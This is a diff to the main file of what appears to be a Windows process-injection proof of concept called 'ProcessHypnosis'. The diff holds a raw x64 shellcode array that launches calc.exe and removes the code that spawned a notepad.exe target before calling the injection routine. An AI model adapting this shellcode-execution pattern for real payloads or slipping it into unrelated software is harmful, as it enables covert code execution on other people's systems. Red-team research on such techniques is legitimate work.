@@ -1,7 +1,5 @@
 #include "ProcessHypnosis.h"
 
-#define TARGET_PROCESS L"C:\\Windows\\System32\\notepad.exe"
-
 int main()
 {
 
@@ -16,21 +14,10 @@ int main()
   0x89, 0xd7, 0x48, 0x31, 0xd2, 0x52, 0x52, 0x48, 0xb9, 0x63, 0x61, 0x6c, 0x63, 0x2e, 0x65, 0x78, 0x65, 0x51, 0x48,
   0x89, 0xe1, 0x48, 0x83, 0xec, 0x50, 0xff, 0xd7, 0x48, 0x83, 0xc4, 0x68, 0xc3 };
 
-
-		DWORD ProcessId = 0;
-		DWORD ThreadId = 0;
-		HANDLE ProcessHandle = NULL;
-
 		SIZE_T PayloadSize = sizeof(Shellcode);
 
-		if (!CreateTargetProcess(TARGET_PROCESS, &ProcessHandle, &ProcessId, &ThreadId))
-		{
-			WARN("Failed To Create a New Process: %ls", TARGET_PROCESS);
-			PRINT_ERROR("CreateTargetProcess");
-			return 1;
-		}
 
-		if (!ExecuteProcessHypnosis(Shellcode, PayloadSize, ProcessHandle, ProcessId, ThreadId))
+		if (!ExecuteProcessHypnosis(Shellcode, PayloadSize))
 		{
 			PRINT_ERROR("ExecuteProcessHypnosis");
 			return 1;
